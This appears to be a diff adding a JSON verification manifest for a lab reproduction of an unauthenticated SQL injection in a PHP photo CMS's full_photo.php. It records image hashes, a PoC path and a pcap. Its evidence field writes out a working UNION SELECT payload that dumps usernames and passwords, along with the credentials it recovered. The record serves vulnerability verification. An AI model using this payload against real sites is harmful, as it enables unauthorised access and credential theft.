@@ -1,0 +1,28 @@
+{
+  "schema": 1,
+  "software": "php-basic-photo-cms",
+  "version": "02746c9",
+  "image": {
+    "tag": "php-basic-photo-cms:02746c9",
+    "digest": "sha256:fff03999add2d43e584b5fff1d385d935297f9ab03c3d7c78dcb29ce11519a25",
+    "role": "repro",
+    "tar_sha256": "071e01f9097a5cb3408810d614c4195e976048975369654df6c20a5482cfb060",
+    "tar_bytes": 655017472
+  },
+  "cves": [
+    {
+      "id": "CVE-2026-156516",
+      "title": "CVE-2026-156516 —— php-basic-photo-cms 02746c9 full_photo.php id 参数未认证 SQL 注入（DatabaseObject::find_by_id 字符串拼接）",
+      "verdict": "PASS",
+      "evidence": "unauth GET /full_photo.php?id=0 UNION SELECT 1,2,3,4,CONCAT('[LAB] ',username,':',password) FROM users LIMIT 1-- - renders '[LAB] tej:tej123'; LIMIT 1,1 -> '[LAB] test:test123'; GROUP_CONCAT dumps all three users; @@version:database() -> 'MariaDB 10.11.19...:tejgallery'; boolean-blind SUBSTRING(pw,1,1)='t' true / 'z' false work; 1=1 vs 1=2 control; patched site (prepared statement) blocks every payload and shows no blind oracle",
+      "poc": "poc/cve-2026-156516.py",
+      "report": "REPORT-CVE-2026-156516.md",
+      "verified_on": "sha256:fff03999add2d43e584b5fff1d385d935297f9ab03c3d7c78dcb29ce11519a25",
+      "verified_at": "2026-12-22T22:23:59Z",
+      "nonce": "RV-91a4e0aad2dbbf143389d22f",
+      "pcap": "evidence/CVE-2026-156516.pcap",
+      "pcap_sha256": "7dd7426d58864591aebdce7abdf513827d1c61f9446fb8492382b846537a44b0",
+      "pcap_packets": 230
+    }
+  ]
+}
